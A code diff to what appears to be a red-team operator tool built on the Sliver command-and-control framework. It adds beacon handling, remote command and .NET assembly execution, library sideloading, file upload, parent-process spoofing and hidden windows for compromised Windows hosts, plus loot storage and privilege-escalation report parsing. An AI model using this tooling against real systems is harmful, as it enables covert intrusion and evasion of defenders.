@@ -1,20 +1,63 @@
 """Base operation utilities shared by all operation modules."""
 
+import asyncio
 import gzip
 import logging
 from pathlib import Path
 
 from ..core import sliver_client, task_manager
 from ..core.async_bridge import submit_async
-from ..core.database import get_db, execute_write
+from ..core.database import get_db, execute_write, execute_write_returning, get_active_engagement_id
 from ..core.config import LOOT_DIR
 
 logger = logging.getLogger(__name__)
+
+# Default beacon task timeout (seconds).  Beacons queue tasks and resolve
+# them on next check-in, so this needs to be generous.
+BEACON_TASK_TIMEOUT = 600
 
 # Default sacrificial process settings
 DEFAULT_PROCESS = r"C:\Windows\System32\WerFault.exe"
 DEFAULT_PROCESS_ARGS = ["-u", "-p", "1234", "-s", "65536"]
 DEFAULT_PPID_NAME = "explorer.exe"
+
+
+def _set_request_id(req, interact):
+    """Set the correct Request ID field for a session or beacon interact object.
+
+    Sessions use Request.SessionID, beacons use Request.BeaconID.
+    """
+    if hasattr(interact, "_beacon") and interact._beacon is not None:
+        req.Request.BeaconID = interact._beacon.ID
+    else:
+        req.Request.SessionID = interact._session.ID
+
+
+def get_target_obj(interact):
+    """Return the underlying protobuf object (session or beacon) from an interact.
+
+    Useful for reading properties like Username, Hostname, Arch, etc.
+    """
+    if hasattr(interact, "_beacon") and interact._beacon is not None:
+        return interact._beacon
+    return interact._session
+
+
+def _is_beacon(interact) -> bool:
+    """Check if an interact object is a beacon (vs a session)."""
+    return hasattr(interact, "_beacon") and interact._beacon is not None
+
+
+async def _await_beacon_result(result, timeout: int = BEACON_TASK_TIMEOUT):
+    """Await a beacon task future if needed.
+
+    Beacon methods return asyncio.Future objects that resolve when the
+    beacon checks in and the task result is available.  Session methods
+    return the result directly.
+    """
+    if asyncio.isfuture(result):
+        return await asyncio.wait_for(result, timeout=timeout)
+    return result
 
 
 class BaseOperation:
@@ -47,8 +90,8 @@ class BaseOperation:
             self.log(f"[*] {cmd_type} -- {exe}")
 
     async def get_session(self):
-        """Get interactive session (backward compat)."""
-        return await sliver_client.interact_session(self.session_id)
+        """Get interactive session or beacon depending on target_type."""
+        return await self.get_interact()
 
     async def get_interact(self):
         """Get interactive session or beacon depending on target_type."""
@@ -89,10 +132,11 @@ class BaseOperation:
         size_bytes: int = None,
     ):
         hostname = self._resolve_hostname()
-        execute_write(
+        engagement_id = get_active_engagement_id()
+        local_loot_id = execute_write_returning(
             """INSERT INTO loot (operation_id, session_id, action_id, loot_type, name,
-               description, file_path, content, remote_path, size_bytes, hostname)
-               VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)""",
+               description, file_path, content, remote_path, size_bytes, hostname, engagement_id, source)
+               VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, 'local')""",
             (
                 self.op_id,
                 self.session_id,
@@ -105,10 +149,11 @@ class BaseOperation:
                 remote_path,
                 size_bytes,
                 hostname,
+                engagement_id,
             ),
         )
 
-        # Also push to Sliver server loot store (fire-and-forget)
+        # Push to Sliver server and record the server-assigned loot ID for dedup
         try:
             data = None
             if file_path and Path(file_path).exists():
@@ -117,7 +162,16 @@ class BaseOperation:
                 data = content.encode("utf-8")
             if data:
                 loot_name = f"{name} [{self.session_id[:8]}]"
-                submit_async(sliver_client.server_loot_add(loot_name, data))
+
+                async def _push_and_record():
+                    server_id = await sliver_client.server_loot_add(loot_name, data)
+                    if server_id and local_loot_id:
+                        execute_write(
+                            "UPDATE loot SET server_loot_id = ? WHERE id = ?",
+                            (server_id, local_loot_id),
+                        )
+
+                submit_async(_push_and_record())
         except Exception:
             pass  # Best-effort, don't fail the operation
 
@@ -139,7 +193,12 @@ async def resolve_ppid(session, ppid_value: str) -> int:
         pass
     # It's a process name — resolve via ps()
     try:
-        processes = await session.ps()
+        result = await session.ps()
+        # For beacons, ps() returns a Future that resolves to a Ps protobuf
+        if asyncio.isfuture(result):
+            result = await asyncio.wait_for(result, timeout=BEACON_TASK_TIMEOUT)
+        # result may be a Ps protobuf (with .Processes) or a list
+        processes = getattr(result, "Processes", result) if not isinstance(result, list) else result
         for proc in processes:
             if hasattr(proc, "Executable") and proc.Executable.lower() == ppid_value.lower():
                 return proc.Pid
@@ -210,7 +269,12 @@ async def resolve_shellcode_pid(session, pid_value: str) -> int:
     except ValueError:
         pass
     try:
-        processes = await session.ps()
+        result = await session.ps()
+        # For beacons, ps() returns a Future that resolves to a Ps protobuf
+        if asyncio.isfuture(result):
+            result = await asyncio.wait_for(result, timeout=BEACON_TASK_TIMEOUT)
+        # result may be a Ps protobuf (with .Processes) or a list
+        processes = getattr(result, "Processes", result) if not isinstance(result, list) else result
         for proc in processes:
             if hasattr(proc, "Executable") and proc.Executable.lower() == pid_value.lower():
                 return proc.Pid
@@ -222,15 +286,20 @@ async def resolve_shellcode_pid(session, pid_value: str) -> int:
 async def upload_overwrite(session, remote_path: str, data: bytes, timeout: int = 300):
     """Upload a file to the target with Overwrite=true.
 
-    sliver-py 0.0.19's UploadReq proto doesn't include the Overwrite field
-    (added in newer Sliver servers as field 7).  We build the request normally,
-    serialize it, then append the Overwrite field as raw protobuf bytes so the
-    server accepts the upload even when the file already exists.
+    For beacons, falls back to sliver-py's upload() which handles the beacon
+    task lifecycle (queueing + future resolution on check-in).
+
+    For sessions, builds a raw protobuf request with Overwrite=true appended,
+    since sliver-py 0.0.19's UploadReq doesn't include that field.
     """
+    if _is_beacon(session):
+        result = await session.upload(remote_path, data)
+        return await _await_beacon_result(result, timeout=timeout)
+
     from sliver.pb.sliverpb import sliver_pb2
 
     req = sliver_pb2.UploadReq(Path=remote_path, Data=data, IsIOC=False)
-    req.Request.SessionID = session._session.ID
+    _set_request_id(req, session)
     req.Request.Timeout = int(timeout * 1_000_000_000)
 
     # Append Overwrite=true (field 7, wire type 0/varint, value 1)
@@ -247,19 +316,54 @@ async def upload_overwrite(session, remote_path: str, data: bytes, timeout: int 
 
 async def execute_long(
     session, exe: str, args: list[str] = None, output: bool = True,
-    timeout: int = 300, ppid: int = 0,
+    timeout: int = 300, ppid: int = 0, hidden: bool = True,
 ):
-    """Execute a command with a custom timeout and optional PPID spoofing.
+    """Execute a command with a custom timeout, optional PPID spoofing, and hidden window.
 
-    sliver-py's session.execute() hardcodes timeout=self.timeout and
-    doesn't expose PPid.  This builds the request manually.
+    For beacons, falls back to sliver-py's execute() which handles the beacon
+    task lifecycle.  PPid spoofing and hidden window are not available for beacons.
+
+    For Windows sessions, uses the ExecuteWindows RPC which supports HideWindow.
+    For non-Windows sessions, uses the standard Execute RPC (hidden is ignored).
     """
+    if _is_beacon(session):
+        if ppid:
+            logger.debug("PPid spoofing not supported for beacons, ignoring ppid=%d", ppid)
+        result = await session.execute(exe, args or [], output)
+        return await _await_beacon_result(result, timeout=timeout)
+
     from sliver.pb.sliverpb import sliver_pb2
 
+    target_os = getattr(get_target_obj(session), "OS", "").lower()
+
+    if target_os == "windows":
+        # Use ExecuteWindows RPC for HideWindow support
+        req = sliver_pb2.ExecuteWindowsReq(
+            Path=exe, Args=args or [], Output=output,
+        )
+        if ppid:
+            req.PPid = ppid
+        _set_request_id(req, session)
+        req.Request.Timeout = int(timeout * 1_000_000_000)
+
+        # sliver-py 0.0.19 doesn't expose HideWindow (field 7) on ExecuteWindowsReq.
+        # Append it as raw protobuf: tag (7 << 3)|0 = 0x38, value 0x01.
+        base_bytes = req.SerializeToString()
+        extra = b"\x38\x01" if hidden else b""
+        raw_request = base_bytes + extra
+
+        call = session._channel.unary_unary(
+            "/rpcpb.SliverRPC/ExecuteWindows",
+            request_serializer=lambda x: x,
+            response_deserializer=sliver_pb2.Execute.FromString,
+        )
+        return await call(raw_request, timeout=timeout)
+
+    # Non-Windows: standard Execute RPC (no HideWindow support)
     req = sliver_pb2.ExecuteReq(Path=exe, Args=args or [], Output=output)
     if ppid:
         req.PPid = ppid
-    req.Request.SessionID = session._session.ID
+    _set_request_id(req, session)
     req.Request.Timeout = int(timeout * 1_000_000_000)
     return await session._stub.Execute(req, timeout=timeout)
 
@@ -285,21 +389,29 @@ async def execute_assembly_inprocess(
 ):
     """Execute a .NET assembly in-process with a long timeout.
 
-    sliver-py's execute_assembly() doesn't expose InProcess or per-call
-    timeout, so we build the protobuf request and call the gRPC stub directly.
+    For beacons, falls back to sliver-py's execute_assembly() which handles
+    the beacon task lifecycle.  InProcess, PPid, ProcessArgs, and per-call
+    timeout are not available for beacons — the assembly runs in the
+    standard sacrificial process mode instead.
 
-    Arguments can be a string (split on whitespace) or a list of strings
-    (each element becomes one Main(string[] args) entry).
-
-    Note: Sliver's server converts Request.Timeout via Go's time.Duration()
-    which uses nanoseconds.  We must pass seconds * 1e9 so the server
-    doesn't fall back to its 30-second minimum.
-
-    Note: sliver-py has Arguments as scalar string (field 2) but the server
-    expects repeated string.  We serialize the request without Arguments,
-    then manually append each arg as a separate field-2 entry so the
-    implant receives them as individual Main(string[] args) elements.
+    For sessions, builds the protobuf request manually to support InProcess,
+    PPid, ProcessArgs, repeated string arguments, and custom timeout.
     """
+    # Normalize arguments to a single string for the sliver-py fallback
+    if isinstance(arguments, list):
+        arg_str = " ".join(arguments)
+    else:
+        arg_str = arguments or ""
+
+    if _is_beacon(session):
+        if ppid:
+            logger.debug("PPid spoofing not supported for beacons, ignoring")
+        result = await session.execute_assembly(
+            assembly, arg_str, process or DEFAULT_PROCESS,
+            False, "x84", "", "", "",
+        )
+        return await _await_beacon_result(result, timeout=timeout)
+
     from sliver.pb.sliverpb import sliver_pb2
 
     req = sliver_pb2.ExecuteAssemblyReq()
@@ -314,7 +426,7 @@ async def execute_assembly_inprocess(
     req.InProcess = True
     if ppid:
         req.PPid = ppid
-    req.Request.SessionID = session._session.ID
+    _set_request_id(req, session)
     req.Request.Timeout = int(timeout * 1_000_000_000)
 
     # Build argument list: accept str (split on whitespace) or list[str]
@@ -361,14 +473,22 @@ async def execute_assembly_sacrificial(
 ):
     """Execute a .NET assembly in a sacrificial process with a long timeout.
 
-    Uses the standard (non-in-process) execute-assembly path.  sliver-py's
-    execute_assembly() doesn't expose per-call timeout so we build the
-    protobuf request and call the gRPC stub directly.
+    For beacons, falls back to sliver-py's execute_assembly() which handles
+    the beacon task lifecycle.  PPid, ProcessArgs, and per-call timeout are
+    not available for beacons.
 
-    For the sacrificial-process path, Donut joins all arguments with spaces
-    and bakes them into the shellcode, so sending Arguments as a scalar
-    string (sliver-py's encoding) is fine.
+    For sessions, builds the protobuf request manually to support PPid,
+    ProcessArgs, and custom timeout.
     """
+    if _is_beacon(session):
+        if ppid:
+            logger.debug("PPid spoofing not supported for beacons, ignoring")
+        result = await session.execute_assembly(
+            assembly, arguments, process or DEFAULT_PROCESS,
+            False, "x84", "", "", "",
+        )
+        return await _await_beacon_result(result, timeout=timeout)
+
     from sliver.pb.sliverpb import sliver_pb2
 
     req = sliver_pb2.ExecuteAssemblyReq()
@@ -383,7 +503,7 @@ async def execute_assembly_sacrificial(
     req.InProcess = False
     if ppid:
         req.PPid = ppid
-    req.Request.SessionID = session._session.ID
+    _set_request_id(req, session)
     req.Request.Timeout = int(timeout * 1_000_000_000)
 
     # Append ProcessArgs as repeated string field 11 entries
@@ -425,10 +545,20 @@ async def sideload_with_params(
 ):
     """Sideload a shared library with PPid and ProcessArgs support.
 
-    sliver-py 0.0.19's sideload() doesn't pass PPid or ProcessArgs fields.
-    We build the SideloadReq manually and append the missing fields as raw
-    protobuf bytes, similar to how upload_overwrite handles the Overwrite field.
+    For beacons, falls back to sliver-py's sideload() which handles the
+    beacon task lifecycle.  PPid and ProcessArgs are not available for beacons.
+
+    For sessions, builds the SideloadReq manually and appends PPid/ProcessArgs
+    as raw protobuf bytes.
     """
+    if _is_beacon(session):
+        if ppid:
+            logger.debug("PPid spoofing not supported for beacons, ignoring")
+        result = await session.sideload(
+            data, process_name or DEFAULT_PROCESS, arguments, entry_point, kill,
+        )
+        return await _await_beacon_result(result, timeout=timeout)
+
     from sliver.pb.sliverpb import sliver_pb2
 
     req = sliver_pb2.SideloadReq(
@@ -438,7 +568,7 @@ async def sideload_with_params(
         EntryPoint=entry_point,
         Kill=kill,
     )
-    req.Request.SessionID = session._session.ID
+    _set_request_id(req, session)
     req.Request.Timeout = int(timeout * 1_000_000_000)
 
     base_bytes = req.SerializeToString()
@@ -526,3 +656,46 @@ def save_loot_file(op_id: str, session_id: str, filename: str, data: bytes) -> s
         f.write(data)
 
     return str(file_path)
+
+
+def generate_peas_report(raw_output: str, output_dir: str, loot_id: int) -> str | None:
+    """Run ParsingPeas on raw WinPEAS/LinPEAS output.
+
+    Generates an HTML report + companion JSON in *output_dir*.
+    Patches the HTML so the JSON fetch uses an absolute URL that works
+    when the report is served via iframe.
+
+    Returns the HTML report file path, or None on failure.
+    """
+    try:
+        from .peas_parser import PeasParser, ReportGenerator
+    except Exception as e:
+        logger.warning(f"ParsingPeas parser not available: {e}")
+        return None
+
+    try:
+        parser = PeasParser(raw_output)
+        parser.parse()
+
+        generator = ReportGenerator(parser, output_dir)
+        report_name = generator.generate()
+        report_path = Path(output_dir) / report_name
+
+        # The HTML template references the JSON via a relative filename e.g.
+        #   const TERMINAL_FILE = 'terminal_host_20260301.json';
+        # Inside an iframe served at /results/report/<id>, the browser resolves
+        # relative fetches against that URL path.  Patch it to use the
+        # report-asset endpoint so the JSON loads correctly.
+        json_name = f"terminal_{parser.hostname}_{generator.timestamp}.json"
+        html_content = report_path.read_text(encoding="utf-8")
+        html_content = html_content.replace(
+            f"'{json_name}'",
+            f"'/results/report-asset/{loot_id}/{json_name}'",
+        )
+        report_path.write_text(html_content, encoding="utf-8")
+
+        logger.info(f"ParsingPeas report generated: {report_path}")
+        return str(report_path)
+    except Exception as e:
+        logger.warning(f"Failed to generate ParsingPeas report: {e}")
+        return None
